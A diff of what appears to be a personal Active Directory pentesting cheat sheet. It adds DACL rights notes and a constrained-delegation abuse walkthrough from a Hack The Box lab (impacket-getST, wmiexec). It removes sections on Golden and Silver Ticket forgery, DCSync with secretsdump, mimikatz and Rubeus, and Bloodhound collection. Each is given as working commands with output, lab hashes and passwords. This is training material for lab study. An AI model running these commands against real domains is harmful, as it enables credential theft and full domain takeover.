@@ -463,6 +463,21 @@ ESC3
 ESC16
 ```
 
+**DACL Key Concepts**
+
+* `Access Control Entries (ACEs)`: A DACL is made up of multiple ACEs. Each ACE defines the specific access rights for a user or group. 
+* `Permissions`: Permissions define the specific actions a user or group can perform on an object.
+* `Rights` : Rights are a higher-level abstraction of permissions
+
+  - `GenericAll`: Grants full control over an object (e.g., modify properties, reset passwords, etc.).
+  - `GenericWrite`: Allows modification of some object properties.
+  - `WriteDACL`: Lets the user modify the DACL itself, potentially escalating privileges.
+  - `WriteOwner`: Grants the ability to take ownership of the object, allowing further privilege modification.
+  - `ReadProperty`: Allows reading of object properties (e.g., attributes in a user object).
+  - `AllExtendedRights`: Grants special rights for advanced operations, like resetting passwords or enabling delegation.
+  - `Delete`: Grants the ability to delete the object.
+  - `ReadDACL`: Allows reading the object’s access permissions without being able to change them.
+  - `ForceChangePassword`: Allows forcing a user to change their password without knowing the current one.
 
 
 # ENUMERATION
@@ -851,6 +866,127 @@ nptupdate <IP>
 
 # DELEGATON ABUSE
 
+
+
+#### Abuse Constrained Delegation
+[More](https://blog.netwrix.com/2023/04/21/attacking-constrained-delegation-to-elevate-access/)
+
+In theory, constrained delegation limits the damage that could result if an AD account is compromised.  But constrained delegation can be abused.
+
+An Attacker who compromises the plaintext password or password hash of an account that is configured with constrained delegation to a service can then he can impersonate any user in the environment to access that service.
+
+To exploit constrained delegation, we need three key things:
+
+1. A compromised account configured with constrained delegation
+2. A target privileged account to impersonate when requesting access to the service (ie a domain admin )
+3. Information of the machine hosting the service that we will be gaining access to (ie target DC)
+
+**EXAMPLE Scenerio**
+
+Let’s assume the following:
+
+- We have compromised an account with local administrator privileges on a workstation.
+- We used Mimikatz to get a password hash left in memory after a logon, and the associated account (the ‘notadmin’ account) has constrained delegation configured.
+
+Thus, all we have so far is access to the one machine we have landed on and the password hash of an account configured for constrained delegation.
+
+How an Attack Unfolds:
+
+1.  First, let’s check the SPN's for which the constrained delegation of the ‘notadmin’ account is configured for. We can also get this information from bloodhound node info.
+
+2. Now once we know that constrained delegation is configured for the X SPN on the Y Domain Controller.
+
+5. Now we can request the ticket granting ticket (TGT) for the account with constrained delegation configured.
+
+6. Now let’s find a good user to impersonate when accessing this service. This can be found from the member of "Domain Admins" group
+
+6. Then execute the (TGS) ticket granting service request for the account we want to impersonate from Domain Admin group. and then access the target service.
+
+7. Now we can use Pass the Ticket to gain access to the X service as one of the domain admin on the Y Domain Controller.
+
+##### AllowedToDelegate
+
+**Attack Scenerio**
+
+[More](https://tpetersonkth.github.io/2022/05/14/HTB-Intelligence-Writeup.html)
+
+![alt text](https://0xdfimages.gitlab.io/img/image-20210816144106307.webp)
+![alt text](https://0xdfimages.gitlab.io/img/image-20210816144237665.webp)
+
+We have compromised user `Ted.Graves`, Ted.Graves is a member of the ITSUPPORT group which has the ReadGMSAPassword permission on the SVC_INT account. This means that we can read the `SVC_INT` account’s password and thus compromise it
+
+The graph also shows that the SVC_INT account has the `AllowedToDelegate` permission on the domain controller! This means that SVC_INT is allowed to perform Kerberos Constrained Delegation on the target domain controller. Consequently, the SVC_INT account can impersonate any user when accessing any service running on the domain controller. As such, we could abuse this permission to compromise the administrator account which has administrative access on the domain controller.
+
+We already exploited `ReadGMSAPassword` above and got the password now we will Abuse `AllowedToDelegate` permission.
+
+```
+1. First lets check the SPN for which the constrained delegation of the 'SVC_INT account is configured for. In this case We can find this information in bloodhound by selecting the SVC_INT node, clicking the Node Info tab and checking the Allowed To Delegate field. By looking at this field, we can discover that the SPN of the domain controller is` WWW/dc.intelligence.htb`.
+
+2. Now that we have the SPN of the domain controller, we need to get a Ticket Granting Ticket (TGT) for SVC_INT  then use that TGT to get (TGS) ie service Ticket for user which we are impersonating ie the `administrator` user  which is part of Domain Admins group. Theoritcally here requesting TGT is called Requesting S4U2self and using that TGT to get TGS for administrator is called Requesting S4U2Proxy. We could attempt to do this `impacket-getST` as demonstrated, Note that hash we got by abusing `ReadGMSAPassword` in this case.
+
+3. The script automatically writes this TGT to a file named “administrator.ccache”. The next step is to use this Service Ticket to log in to the domain controller as the administrator user using Pass the Ticket, we will use `impacket-wmiexec` for that. To ensure that we use the generated TGT for Kerberos authentication, we create an environment variable named “KRB5CCNAME” which points to the administrator@www_dc.intelligence.htb@INTELLIGENCE.HTB.ccache file. Then, we run wmiexec with the -k and -no-pass flags, to instruct it to authenticate using Kerberos. We also provide it with the target user and host as the last argument. Upon execution of the wmiexec command, we obtain administrative access to the domain controller, meaning that we have successfully compromised the entire domain!.
+
+```
+
+1. First lets check the SPN for which the constrained delegation of the 'SVC_INT account is configured for.
+
+We can find this information in bloodhound by selecting the SVC_INT node, clicking the Node Info tab and checking the Allowed To Delegate field. By looking at this field, we can discover that the SPN of the domain controller is` WWW/dc.intelligence.htb`.
+
+![alt text](https://tpetersonkth.github.io/assets/2022-05-14-HTB-Intelligence-Writeup/bAllowedToDelegate.png)
+
+2. Now that we have the SPN of the domain controller, we need to get a Ticket Granting Ticket (TGT) for SVC_INT  then use that TGT to get (TGS) ie service Ticket for user which we are impersonating ie the `administrator` user  which is part of Domain Admins group. Theoritcally here requesting TGT is called Requesting S4U2self and using that TGT to get TGS for administrator is called Requesting S4U2Proxy.
+
+We could attempt to do this impacket as demonstrated below, Note that hash we got by abusing `ReadGMSAPassword` in this case.
+```
+impacket-getST -spn www/dc.intelligence.htb -hashes :b05dfb2636385604c6d36b0ca61e35cb -dc-ip 10.10.10.248 -impersonate administrator intelligence.htb/svc_int
+```
+
+In Case you got error - Kerberos SessionError: KRB_AP_ERR_SKEW(Clock skew too great), we can fix this timestamp issue for kerberos using below command. then run above impacket command again
+```
+└─$ sudo apt-get install ntpdate
+└─$ sudo timedatectl set-ntp 0
+└─$ date && sudo ntpdate -s intelligence.htb && date
+```
+```
+└─$ impacket-getST -spn www/dc.intelligence.htb -hashes :b05dfb2636385604c6d36b0ca61e35cb -dc-ip 10.10.10.248 -impersonate administrator intelligence.htb/svc_int
+Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies 
+
+[-] CCache file is not found. Skipping...
+[*] Getting TGT for user
+[*] Impersonating administrator
+/usr/share/doc/python3-impacket/examples/getST.py:380: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
+  now = datetime.datetime.utcnow()
+/usr/share/doc/python3-impacket/examples/getST.py:477: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
+  now = datetime.datetime.utcnow() + datetime.timedelta(days=1)
+[*] Requesting S4U2self
+/usr/share/doc/python3-impacket/examples/getST.py:607: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
+  now = datetime.datetime.utcnow()
+/usr/share/doc/python3-impacket/examples/getST.py:659: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
+  now = datetime.datetime.utcnow() + datetime.timedelta(days=1)
+[*] Requesting S4U2Proxy
+[*] Saving ticket in administrator@www_dc.intelligence.htb@INTELLIGENCE.HTB.ccache
+```
+
+3. The script automatically writes this TGT to a file named “administrator.ccache”. The next step is to use this Service Ticket to log in to the domain controller as the administrator user using Pass the Ticket, we will use `impacket-wmiexec` for that.
+
+To ensure that we use the generated TGT for Kerberos authentication, we create an environment variable named “KRB5CCNAME” which points to the administrator@www_dc.intelligence.htb@INTELLIGENCE.HTB.ccache file. Then, we run wmiexec with the -k and -no-pass flags, to instruct it to authenticate using Kerberos. We also provide it with the target user and host as the last argument. Upon execution of the wmiexec command, we obtain administrative access to the domain controller, meaning that we have successfully compromised the entire domain!.
+
+```
+┌──(kali㉿kali)-[~/CredentialDumping]
+└─$ export KRB5CCNAME=administrator@www_dc.intelligence.htb@INTELLIGENCE.HTB.ccache
+                                                    
+┌──(kali㉿kali)-[~/CredentialDumping]
+└─$ impacket-wmiexec -k -no-pass administrator@dc.intelligence.htb                 
+Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] SMBv3.0 dialect used
+[!] Launching semi-interactive shell - Careful what you execute
+[!] Press help for extra shell commands
+C:\>whoami
+intelligence\administrator
+
+C:\>
+```
 #### RBCD
 
 **Resource-Based Constrained Delegation (RBCD)**
@@ -1492,508 +1628,6 @@ This is one of the most useful tables to memorize:
 | Replication Rights                | DCSync                                      |
 
 
-
-
-# TICKET FORGERY (PERSISTENCE)
-
-#### Golden Ticket (Forged TGT)
-
-Every TGT issued by the KDC is protected using the KRBTGT account's secret key., A Golden Ticket attack is a Kerberos attack where an attacker obtains the KRBTGT account hash and uses it to forge their own TGT (Ticket Granting Ticket). The forged TGT allows the attacker to impersonate any user, including Domain Admins, without knowing their passwords.
-The attacker never needs the victim's password.
-
-[!NOTE] Attack Requirements: To perform a Golden Ticket attack, the attacker must already have high privileges and obtain the KRBTGT hash. Typically: Domain Admin or DC compromise or DCSync attack is required first. This is why Golden Ticket is usually a post-compromise persistence technique
-
-```
-Attacker
-   |
-   | Obtains KRBTGT hash
-   v
-
-KRBTGT Hash
-   |
-   | Forge TGT
-   v
-
-Fake TGT for:
-Administrator
-Domain Admin
-Any User
-
-   |
-   v
-
-Domain Controller accepts it
-```
-
-Kerberoasting vs Golden Ticket
-
-| Feature                     | Kerberoasting                       | Golden Ticket               |
-| --------------------------- | ----------------------------------- | --------------------------- |
-| Target                      | Service account passwords           | KRBTGT account              |
-| Goal                        | Recover service account credentials | Forge TGTs                  |
-| Requires                    | Any authenticated domain user       | KRBTGT hash                 |
-| Cracking involved?          | Yes (offline cracking)              | No                          |
-| Initial or Post-compromise? | Initial privilege escalation        | Post-compromise persistence |
-| Ticket involved             | TGS                                 | TGT                         |
-| Impact                      | Compromise service account          | Full domain compromise      |
-
-
-
-Perform Attack
-
-1. Create forged TGT with stolen krbtgt hash to gain domain admin access.
-
-```
-# Using Mimikatz (requires krbtgt hash)
-kerberos::golden /user:Administrator /domain:DOMAIN.COM /sid:S-1-5-21-XXX-XXX-XXX /krbtgt:KRBTGT_HASH /id:500
-
-# Using Impacket
-ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-XXX-XXX-XXX -domain DOMAIN.COM Administrator
-```
-Using Golden Tickets
-```
-# Set ticket
-export KRB5CCNAME=Administrator.ccache
-
-# Access any resource
-psexec.py DOMAIN/Administrator@target.com -k -no-pass
-```
-
-
-#### Silver Ticket (Forged TGS)
-
-A Silver Ticket attack is a Kerberos attack where an attacker obtains the password hash (or AES key) of a service account and uses it to forge TGS (Service Tickets) for that specific service.
-
-From an attacker's perspective, a Silver Ticket attack makes sense when the goal is to access a specific service without relying on the Domain Controller. because Attacker can directly go to service, instead of going it via domain controller.
-
-[!Note] Requirements for a Silver Ticket Attack: Requirements for a Silver Ticket Attack ie (NTLM Hash or AES key), secondly The attacker must know Service Type (CIFS, MSSQL, HTTP, etc.), SPN and target server, Domain Name, Domain SID and Target User Identity
-
-a Silver Ticket does not require Domain Admin or Compromised Domain Controller.
-
-```
-TGT  --> Protected by KRBTGT key
-
-TGS  --> Protected by Service Account key
-```
-for example If an attacker gets the hash of the account running a service, they can create fake TGS tickets for that service.
-```
-MSSQLSvc/sql01      --> svc_sql hash
-HTTP/web01          --> svc_web hash
-CIFS/fileserver01   --> computer account hash
-```
-
-For example, Suppose the attacker has: svc_sql hash, Now The attacker creates the service ticket themselves. The attacker directly presents the forged ticket to the service, The SQL server checks: Can I decrypt this ticket using my service key? the answer will be yes, because the attacker used the correct service account hash, The service accepts the ticket.
-
-```
-Attacker
-     |
-     | Forge TGS
-     v
-Fake SQL Service Ticket
-
-
-Fake TGS
-     |
-     v
-Signed/Encrypted
-using svc_sql key
-```
-
-
-Silver Tickets can be more dangerous than Golden Tickets – while the scope is more limited than Golden Tickets, the required hash is easier to get and there is no communication with a DC when using them, so detection is more difficult than Golden Tickets.
-
-What it is? - Silver Tickets are forged Kerberos Ticket Granting Service (TGS) tickets, also called service tickets.
-As shown in the following graphic, there is no AS-REQ / AS-REP (steps 1 & 2) and no TGS-REQ / TGS-REP (steps 3 & 4) communication with the Domain Controller. Since a Silver Ticket is a forged TGS, there is no communication with a Domain Controller.
-![alt text](https://adsecurity.org/wp-content/uploads/2015/04/Visio-SilverTicket-Comms.png)
-[More](https://0xdf.gitlab.io/2023/06/17/htb-escape.html#beyond-root---silver-ticket)
-[More](https://adsecurity.org/?p=2011)
-
-Typically when you want to authenticate to MSSQL, you ask for a Kerberos ticket for the service principle name (SPN). That request goes to the key distribution center (KDC) (typically the domain controller), where it looks up the user associated with that SPN, checks if the requested user is supposed to have access, and after a couple rounds of communication, returns a ticket for the user, encrypting it with the NTLM hash of the service account. Now when the user gives that ticket to the service, the service can decrypt it and use it as authentication.
-
-In a Silver Ticket attack, all the communication with the DC is skipped. The attacker forges the service ticket (also called a TGS), and encrypts it with the service account’s NTLM, by doing so he'll be able to impersonate any user on MSSQL.
-
-##### Ticketer.py
-
-EXAMPLE FROM ESCAPE - HTB ROOM
-https://0xdf.gitlab.io/2023/06/17/htb-escape.html#beyond-root---silver-ticket
-
-Here on target we have a MSSQL service , we already have a user with which this service is running ie sql_svc with password REGGIE1234ronnie , found via xp_dirtree and responder
-
-1. Collect Information
-To generate a Silver Ticket, using ticketer.py, we will need the following information:
-https://0xdf.gitlab.io/2023/06/17/htb-escape.html#collect-information
-```
-The NTLM hash for sql_svc.
-The domain SID.
-The domain name.
-A SPN (it doesn’t have to be a valid SPN).
-The name of the user to impersonate.
-```
-- If you have password and want to generate NTLM hash, you can do it using python `hashlib`
-
-```
-# NTLM is an MD4 with UTF-16 little ending encoding.
-
->>> import hashlib
->>> hashlib.new('md4', 'REGGIE1234ronnie'.encode('utf-16le')).digest().hex()
-'1443ec19da4dac4ffc953bca1b57b4cf'
-```
-
-- Get Domain SID
-
-`Get-ADDomain` returns information about the domain, including the SID:
-```
-*Evil-WinRM* PS C:\Users\sql_svc\Documents> Get-ADDomain | fl DomainSID
-
-DomainSID : S-1-5-21-4078382237-1492182817-2568127209
-```
-2. Generate Forged TGS
-
-Calculate the necessary information and saves the TGS in administrator.ccache, use the KRB5CCNAME environment variable to tell your system to use that service ticket to authenticate. This can be done either by running export KRB5CCNAME=administrator.ccache or by including KRB5CCNAME=administrator.ccache before each command
-```
-oxdf@hacky$ ticketer.py -nthash 1443ec19da4dac4ffc953bca1b57b4cf -domain-sid S-1-5-21-4078382237-1492182817-2568127209 -domain sequel.htb -spn doesnotmatter/dc.sequel.htb administrator
-Impacket v0.10.1.dev1+20230608.100331.efc6a1c3 - Copyright 2022 Fortra
-
-[*] Creating basic skeleton ticket and PAC Infos
-[*] Customizing ticket for sequel.htb/administrator
-[*]     PAC_LOGON_INFO
-[*]     PAC_CLIENT_INFO_TYPE
-[*]     EncTicketPart
-[*]     EncTGSRepPart
-[*] Signing/Encrypting final ticket
-[*]     PAC_SERVER_CHECKSUM
-[*]     PAC_PRIVSVR_CHECKSUM
-[*]     EncTicketPart
-[*]     EncTGSRepPart
-[*] Saving ticket in administrator.ccache
-```
-
-2. Connect using forged TGS
-
-With this ticket, you can authenticate to MSSQL as administrator
-```
-oxdf@hacky$ KRB5CCNAME=administrator.ccache mssqlclient.py -k dc.sequel.htb
-Impacket v0.10.1.dev1+20230608.100331.efc6a1c3 - Copyright 2022 Fortra
-
-[*] Encryption required, switching to TLS
-[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master
-[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
-[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
-[*] INFO(DC\SQLMOCK): Line 1: Changed database context to 'master'.
-[*] INFO(DC\SQLMOCK): Line 1: Changed language setting to us_english.
-[*] ACK: Result: 1 - Microsoft SQL Server (150 7208) 
-[!] Press help for extra shell commands
-SQL (sequel\Administrator  dbo@master)> select suser_name();
-                       
---------------------   
-sequel\Administrator 
-```
-From this point, I can read files from the box as administrator
-```
-SQL (sequel\Administrator  dbo@master)> SELECT * FROM OPENROWSET(BULK N'C:\users\ryan.cooper\desktop\user.txt', SINGLE_CLOB) AS Contents
-BulkColumn                                
----------------------------------------   
-b'358e669396e938f552b34d0ff56916dc\r\n'   
-
-SQL (sequel\Administrator  dbo@master)> SELECT * FROM OPENROWSET(BULK N'C:\users\administrator\desktop\root.txt', SINGLE_CLOB) AS Contents
-BulkColumn                                
----------------------------------------   
-b'26f96af5f692d8c0e334d4706c140e8e\r\n'  
-```
-xp_cmdshell is still disabled, but unlike sql_svc, the administrator user has permissions to enable it:
-```
-SQL (sequel\Administrator  dbo@master)> xp_cmdshell whoami
-[-] ERROR(DC\SQLMOCK): Line 1: SQL Server blocked access to procedure 'sys.xp_cmdshell' of component 'xp_cmdshell' because this component is turned off as part of the security configuration for this server. A system administrator can enable the use of 'xp_cmdshell' by using sp_configure. For more information about enabling 'xp_cmdshell', search for 'xp_cmdshell' in SQL Server Books Online.
-SQL (sequel\Administrator  dbo@master)> EXECUTE sp_configure 'show advanced options', 1
-[*] INFO(DC\SQLMOCK): Line 185: Configuration option 'show advanced options' changed from 0 to 1. Run the RECONFIGURE statement to install.
-SQL (sequel\Administrator  dbo@master)> RECONFIGURE
-SQL (sequel\Administrator  dbo@master)> EXECUTE sp_configure 'xp_cmdshell', 1
-[*] INFO(DC\SQLMOCK): Line 185: Configuration option 'xp_cmdshell' changed from 0 to 1. Run the RECONFIGURE statement to install.
-SQL (sequel\Administrator  dbo@master)> RECONFIGURE
-SQL (sequel\Administrator  dbo@master)> xp_cmdshell whoami
-output           
---------------   
-sequel\sql_svc
-```
-
-
-# GET AD INFO
-#### LDAPDomainDump 
-```
-# Active Directory information dumper via LDAP
-# (LDAP is interesting protocol for gathering information in the recon phase of a pentest of an internal network. A problem is that data from LDAP often is not available in an easy to read format. ldapdomaindump is a tool which aims to solve this problem, by collecting and parsing information available via LDAP and outputting it in a human readable HTML format, as well as machine readable json and csv/tsv/greppable files)
-```
-```
-ldapdomaindump  10.10.131.138 -u 'LAB.ENTERPRISE.THM\contracter-temp' -p 'Password123!'
-```
-[More](https://0xdf.gitlab.io/2024/03/16/htb-manager.html#enumeration-as-operator)
-
-#### BLOODHOUND 
-
-Install and setup Blood hound
-```
-sudo apt update && sudo apt install -y bloodhound
-# After installation completes, start neo4j
-sudo neo4j console
-#  change the default credentials for neo4j. Navigate to http://localhost:7474/ and login with the default credentials
-neo4j neo4j
-# Now that the password has been successfully modified you can finally launch Bloodhound with the new credentials.
-```
-
-```
-bloodhound-python -d 'sequel.htb' -u 'sql_svc' -p 'REGGIE1234ronnie' -c all -ns 10.10.11.202
-```
-```
-bloodhound-python -c All -u jdgodd -p 'JDg0dd1s@d0p3cr3@t0r' -ns 10.10.11.158 -d streamio.htb -dc streamio.htb --zip
-```
-# ABUSE DC REPLICATION
-
-The IT infrastructure of organizations often needs the existence of more than one Domain Controller (DC) for it's Active Directory (AD). For keeping an environment with more than one DC consistent, it is necessary to have the AD objects replicated through those DCs.
-
-Most of the replication related tasks are done using `Directory Replication Service (DRS) Remote Protocol` and the Microsoft API which implements this protocol is called `DRSUAPI`.
-
-How it Does? - The client DC sends a `DSGetNCChanges` request to the another DC server when the first one wants to get AD objects updates from the second one. The response contains a set of updates that the client can apply to its `NC replica`. (NC means Naming context, they define the scope of replication).
-
-It is possible that the set of updates is too large for only one response message. In those cases, multiple DSGetNCChanges requests and responses are done. This process is called replication cycle or simply cycle.
-
-[More](https://wiki.samba.org/index.php/DRSUAPI)
-
-#### DCSync
-
-DCSync Attack is a technique in which domain object impersonates as a 'Domain Controller' and request another Domain Controller in domain to replicate the user credentials via `GetNCChanges` ie leveraging `Directory Replication Service`(DRS) remote protocol.
-
-By doing so, attackers can obtain password hashes, secrets, and other critical data.
-
-##### General
-
-What it requires for domain object to impersonate as a Domain Controller? - It requires following privileges / rights:
-
-1. `DS-Replication-Get-Changes` - Extended right needed to replicate only those changes from a given NC that are also replicated to the Global Catalog (excludes secret domain data)
-2. `DS-Replication-Get-Changes-All` - Control access right that allows the replication of all data in a given replication NC, including secret domain data.
-3. `DS-Replication-Get-Changes-In-Filtered-Set` - (rare, only required in some environments) Replicating Directory Changes In Filtered Set 
-
-Note that Members of the Administrators, Domain Admins, Enterprise Admins, and Domain Controllers groups already have these privileges by default.
-
-[More](https://adsecurity.org/?p=1729)
-
-1. Find if user has DCSync privilege using bloodhound
-- check if account has access to `GetChanges` and `GetChangesAll` on the domain
-![alt text](https://0xdfimages.gitlab.io/img/image-20200715064902861.webp)
-
-2. Add DCSync privilege to a user by abusing DACL
-- check if any object hash writeDACL, then work on adding controlled object to that group or to get control of that object
-
-3. Dump secrets
-
-**secretdump.py**
-```
-python3 /usr/share/doc/python3-impacket/examples/secretsdump.py 'svc_loanmgr:Moneymakestheworldgoround!'@10.10.10.175
-```
-
-**Mimikatz**
-```
-https://0xdf.gitlab.io/2024/11/09/htb-blazorized.html#hash-dump 
-
-# upload the exe file to target - https://github.com/gentilkiwi/mimikatz/releases
-# upload it to shell of user with DCSync privileges only
-
-*Evil-WinRM* PS C:\programdata> .\mimikatz 'lsadump::dcsync /domain:EGOTISTICAL-BANK.LOCAL /user:administrator' exit
-
-```
-
-##### Service Account on DC
-
-When Windows service accounts authenticate over the network, they do so as the machine account on a domain-joined system. Because Service accounts are a type of Machine account only. 
-
-we can verify this using a responder, for example if we control a service account named `iis apppool\defaultapppool`, then if try to open an SMB share on it (net use \\10.10.14.6\doesntmatter), the account we see trying to authenticate is flight\G0$ which is a mcahine account.
-```
-[SMB] NTLMv2-SSP Client   : ::ffff:10.10.11.187
-[SMB] NTLMv2-SSP Username : flight\G0$
-[SMB] NTLMv2-SSP Hash     : G0$::flight:1e589bf41238cf8e:547002306786919B6BB28F45BC6EEA4F:010100000000000080ADD9B1DBEAD801A1870276D7F4D729000000000200080052004F003500320001001E00570049004E002D00450046004B004A004B0059004500500037003900500004003400570049004E002D00450046004B004A004B005900450050003700
-```
-
-If we have control over a service account ie machine account on a DC, then we can just need a ticket for a machine account, using this ticket we can do a DcSync Attack, which is making machine ask Domain Controller for replication of a copy of all its data including password, hashes etc.
-
-Key Point - With a control over service account on a DC, we can request ticket for that machine account and we can do a DCSync attack.
-
-A service account is called as `Microsoft Virtual Account`.
-
-Microsoft States That : ‘Services that run as virtual accounts access network resources by using the credentials of the computer account in the format <domain_name>\<computer_name>$ ‘. This is self-explanatory :)
-
-
-[More](https://0xdf.gitlab.io/2021/11/08/htb-pivotapi-more.html#dcsync)
-[More](https://0xdf.gitlab.io/2023/05/06/htb-flight.html#get-ticket)
-
-**Attack Scenerio 1**
-
-[More](https://0xdf.gitlab.io/2021/11/08/htb-pivotapi-more.html#dcsync)
-
-We have control over service account of MSSQL.
-
-Because I’m running as the service account for MSSQL, if I can authenticate back to the DC over the network as that account, it will be the machine account for the machine MSSQL is running on, which happens to be the DC. And the machine account for the DC has access to do a DC Sync attack, which is basically telling the DC you’d like copies of all of it’s data.
-
-We need `Rebeus` tool for this attack.
-
-[Rebeus](https://github.com/GhostPack/Rubeus). The Rubeus repo doesn’t keep compiled binaries, but the `SharpCollection` repo has a bunch of pre-compiled Windows attack tools. [SharpCollection](https://github.com/Flangvik/SharpCollection)
-I’ll grab the `Rubeus.exe` from `NewFramework_4.0`_Any and upload it
-
-[Rebeus.exe](https://github.com/Flangvik/SharpCollection/blob/master/NetFramework_4.0_Any/Rubeus.exe)
-
-```
-1. Use Rubeus.exe to first get a fake delegation ticket for the machine account.
-2. Save that base64-encoded ticket to a file, and decode it into a new file.
-3. Convert it to ccache format with another Impacket tool, ticketConverter.py
-4. Set that file to be the KRB5CCNAME environment variable so that it is used to authentication on upcoming commands
-5. Adjust Time Skew, update local system time to that of the server at the given IP.
-6. Dump Hashes using DcSync using secretsdump.py
-7. Get Shell using wmiexec.py or psexec.py using Pass-The-Hash.
-```
-1. Use Rubeus.exe to first get a fake delegation ticket for the machine account.
-```
-.\Rubeus.exe tgtdeleg /nowrap
-```
-```
-CMD MSSQL$SQLEXPRESS@PIVOTAPI C:\ProgramData> .\Rubeus.exe tgtdeleg /nowrap
-
-[*] Action: Request Fake Delegation TGT (current user)
-
-[*] No target SPN specified, attempting to build 'cifs/dc.domain.com'
-[*] Initializing Kerberos GSS-API w/ fake delegation for target 'cifs/PivotAPI.LicorDeBellota.htb'
-[+] Kerberos GSS-API initialization success!
-[+] Delegation requset success! AP-REQ delegation ticket is now in GSS-API output.
-[*] Found the AP-REQ delegation ticket in the GSS-API output.
-[*] Authenticator etype: aes256_cts_hmac_sha1
-[*] Extracted the service ticket session key from the ticket cache: 6g2Dq2qtY+Nv3ER+m552rbUHenFM3DxlEdB/yjj3ssg=
-[+] Successfully decrypted the authenticator
-[*] base64(ticket.kirbi):
-
-      doIFeDCCBXSgAwIBBaEDAgEWooIEajCCBGZhggRiMIIEXqADAgEFoRQbEkxJQ09SREVCRUxMT1RBLkhUQqInMCWgAwIBAqEeMBwbBmtyYnRndBsSTElDT1JERUJFTExPVEEuSFRCo4IEFjCCBBKgAwIBEqEDAgECooIEBASCBABJUJ+3dI0WAc0Nc/skPSgNY06KqGmwSNChX7FUMhYv+0MfoPwC4fKCbSO0nnDq1/RDQaUNRcqWl1D1l
-dEObdHU6YyV0ebo6pZ8i4suKjXTX5M/gVz4ONSE4x05HHLSKI1wbmX7lWemSd5vzBmd9pgvp8D8CzN270ncW/c+gbcdv9OJ3EFNChci54AoUm1GbTlV4VJk8bLeTaSG9TmtQc/7pzXxcjBXbQ2hyfh4RaYFfg2LVmPv2x2Dr1/WhhcEaL/TrnIaWnhxZs6kIfmiHqh9c3ZGEgeuW3I9fwd+mUMCJqKOXSCdtgBUh70E+xHasNCqv/WCIfbb/II9
-SHdDCI8Gj7eeRyeL+JY/YOXnHEtDtBcOHOmRHl+pTSRp3gDJyvpv5a7jdZD/4NDnlXtLOTPogKl90NRqpl5TyZShaCT8zso1yOGShy9e62LPTIpGGdEn+0QkilTu6SnKMvFP8peypzXCSHdbigKxrXnCpOlih0cS3RFvOS0l/NWiu2rz1Jf9OK4eStuDaE2MhP+58kozQRyAhKCAVQw02V9g+r9jR+3xe96mKHG00ZPwLRgpRVfcHypgfWy9Hqr
-MtvO8tZpsbpd/+r32bGgce2aVtZp0rgq3NK1aD/ORE4V6AmynfgsQ+S4d53Dc76511AVtS1t11E6I1ilJVcMH+KnxGxOHi578pKSWHNPoUE5aQ58alCYIbljJcM/En16v+r+xM/rr8n9o483ma8b5KBuye5LZ1UB8IwlXSQSZbnB5y0cunIYgdfeBfBBB82ZWQcOx+kDyJIC/LkjBLxdpvPY8iqgk5GSn1KAQAu4lsFbgoRgT0BwhaueURGWNGy
-gRyNe7tPxUp3WJCTrItYEG+JHcERBorY17wvPZ24QcCEjf26k1PiedA0LplVSVzjW+c8dka3JZfsB0hC5HAJzairIt5yFIUy+iuFSNC3aRYUfxXrtGJYNmfwjHsWiUX3sFBUTnSmwZIqB9dgE175fto4C9EEjdOGtQBKHde9Y8foxEJaosVg6XTHNPpft5hmly0uQlEuVFIBOEbMaZ/NfJ7frBF/rMrdR8w2ZLp2+F6A/Akww+5TukENgPCszCL
-P7Y70VP4FXVK34r0JnEg4E8OoMs45iFN3eT9PU/kwNRCthxPx9xKvJd6cT9tzS8x9DbODLTbwhWrVIgTYXk6Fdlh/ogJXOd/DyF6ied0JEmy1znWnLwV2Vf+/ERnKEe0OJup3Pvsy8eNygMLBSMZ50K52Mr0oxplFP4rYXuR1hEoqgXJM++C+R7w4SUcNdtq7VcTpZkphV55YG6YugAaCOvrkwh66vgu0gQ39wrl23aWmli93cGdYC7+v4LzlXm
-qu5j15djwxPFo4H5MIH2oAMCAQCige4Eget9gegwgeWggeIwgd8wgdygKzApoAMCARKhIgQgaAtQsYwuKV21JRM2y619pvqa/Kam3r7S+Pi4vd6wVHChFBsSTElDT1JERUJFTExPVEEuSFRCohYwFKADAgEBoQ0wCxsJUElWT1RBUEkkowcDBQBgoQAApREYDzIwMjExMTA3MjExODE5WqYRGA8yMDIxMTEwODA3MTgxOVqnERgPMjAyMTExMTQ
-yMTE4MTlaqBQbEkxJQ09SREVCRUxMT1RBLkhUQqknMCWgAwIBAqEeMBwbBmtyYnRndBsSTElDT1JERUJFTExPVEEuSFRC
-
-```
-
-2. Save that base64-encoded ticket to a file, and decode it into a new file.
-```
-oxdf@parrot$ base64 -d machine.kirbi.b64 > machine.kirbi
-```
-3. Convert it to ccache format with another Impacket tool, ticketConverter.py
-```
-oxdf@parrot$ ticketConverter.py machine.kirbi machine.ccache
-Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
-
-[*] converting kirbi to ccache...
-[+] done
-```
-4. Set that file to be the KRB5CCNAME environment variable so that it is used to authentication on upcoming commands
-```
-oxdf@parrot$ export KRB5CCNAME=/home/oxdf/hackthebox/pivotapi-10.10.10.240/machine.ccache
-```
-5. Adjust Time Skew, update local system time to that of the server at the given IP.
-```
-oxdf@parrot$ sudo ntpdate -u 10.10.10.240
-```
-6. Dump Hashes using DcSync using secretsdump.py
-```
-oxdf@parrot$ secretsdump.py LICORDEBELLOTA.HTB/pivotapi\$@pivotapi.licordebellota.htb -dc-ip 10.10.10.240 -no-pass -k                                                          
-Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
-
-[-] Policy SPN target name validation might be restricting full DRSUAPI dump. Try -just-dc-user
